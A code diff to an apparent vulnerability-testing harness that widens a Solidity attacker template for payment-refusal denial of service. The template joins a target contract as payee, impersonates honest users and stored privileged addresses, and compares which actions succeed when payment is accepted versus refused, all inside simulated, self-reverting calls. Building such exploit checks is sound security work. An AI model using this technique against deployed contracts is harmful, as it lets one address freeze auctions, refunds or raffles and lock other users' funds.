@@ -1902,31 +1902,34 @@ contract Attacker {
 
 BLOCKING_PAYEE_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
-    /// Denial of service by refusing a payment. The contract pays its previous holder --
-    /// the outbid frontrunner, the creditors of a refund loop -- and reverts if that
-    /// payment fails, so a holder that refuses every payment freezes it for everyone.
+    /// Denial of service by refusing a payment. The contract pays a payee -- the outbid
+    /// frontrunner, every contestant of a cancelled raffle -- and reverts if that payment
+    /// fails, so a payee that refuses every payment freezes the action that pays it.
     ///
     /// The exploit is judged by contrast, in two simulated runs that leave no trace (a call
     /// to ourselves that always reverts, the answer carried out in the revert data): join
-    /// as the payee, then let an honest user act through the same entrypoint with a larger
-    /// stake. It is an exploit only if the honest call is served while we accept payment
-    /// and refused while we refuse it -- the refusal, and nothing else, is what blocks them.
+    /// as a payee, then let somebody else act. Which action the refusal blocks depends on
+    /// the contract, so several are tried -- an honest user repeating the payable call (an
+    /// auction's outbid), an honest user calling the function under repair, and each
+    /// privileged address the contract stores calling it (a raffle's operator ending it).
+    /// An exploit is an action served while we accept payment and refused while we refuse
+    /// it: the refusal, and nothing else, is what blocks it.
     bool internal reject;
 
-    function attack(address t, uint256[] memory) external payable returns (bool) {
-        (bool joinedA, bool servedA) = _ask(t, false);
-        (bool joinedR, bool servedR) = _ask(t, true);
-        return joinedA && servedA && joinedR && !servedR;
+    function attack(address t, uint256[] memory hint) external payable returns (bool) {
+        uint256 accepting = _ask(t, false, hint);
+        uint256 refusing = _ask(t, true, hint);
+        return accepting & ~refusing != 0;
     }
 
-    function _ask(address t, bool refusing) internal returns (bool joined, bool served) {
+    function _ask(address t, bool refusing, uint256[] memory hint) internal returns (uint256) {
         (, bytes memory ret) = address(this).call(
-            abi.encodeWithSelector(this.probeBlocking.selector, t, refusing));
-        if (ret.length != 64) return (false, false);
-        (joined, served) = abi.decode(ret, (bool, bool));
+            abi.encodeWithSelector(this.probeBlocking.selector, t, refusing, hint));
+        return ret.length == 32 ? abi.decode(ret, (uint256)) : 0;
     }
 
-    function probeBlocking(address t, bool refusing) external {
+    /// Bit k set: attempt k was served after we joined.
+    function probeBlocking(address t, bool refusing, uint256[] memory hint) external {
         require(msg.sender == address(this));
         reject = false;
         // Escalating, because joining usually means outbidding someone: the harness's own
@@ -1939,15 +1942,41 @@ contract Attacker {
             (joined, ) = t.call{value: stakes[i]}(__FUND_CALL__);
             if (joined) stake = stakes[i];
         }
-        bool served = false;
+        uint256 served = 0;
         if (joined) {
             reject = refusing;
             address honest = address(0xC0FFEE);
             _vm(abi.encodeWithSignature("deal(address,uint256)", honest, 1000 ether));
-            _vm(abi.encodeWithSignature("prank(address)", honest));
-            (served, ) = t.call{value: stake * 2}(__FUND_CALL__);
+            if (_as(honest, t, stake * 2, __FUND_CALL__)) served |= 1;
+            if (_as(honest, t, 0, __DRAIN_CALL__)) served |= 2;
+            for (uint256 i = 0; i < hint.length && i < 8; ++i) {
+                address who = address(uint160(hint[i]));
+                // The operator is often the deployer -- the harness, a contract -- so an
+                // address with code is still tried; only the target and we are not.
+                if (who == address(0) || who == address(this) || who == t) continue;
+                if (_as(who, t, 0, __DRAIN_CALL__)) served |= 4 << i;
+            }
         }
-        bytes memory out = abi.encode(joined, served);
+        bytes memory out = abi.encode(served);
+        assembly { revert(add(out, 32), mload(out)) }
+    }
+
+    /// One call to `t` as `who`, reverted afterwards if it changed anything, so each
+    /// attempt sees the state right after we joined.
+    function _as(address who, address t, uint256 value, bytes memory data)
+        internal returns (bool ok)
+    {
+        (, bytes memory ret) = address(this).call(
+            abi.encodeWithSelector(this.attemptAs.selector, who, t, value, data));
+        ok = ret.length == 32 && abi.decode(ret, (bool));
+    }
+
+    function attemptAs(address who, address t, uint256 value, bytes memory data) external {
+        require(msg.sender == address(this));
+        _vm(abi.encodeWithSignature("deal(address,uint256)", who, value + 1 ether));
+        _vm(abi.encodeWithSignature("prank(address)", who));
+        (bool ok, ) = t.call{value: value}(data);
+        bytes memory out = abi.encode(ok);
         assembly { revert(add(out, 32), mload(out)) }
     }
 
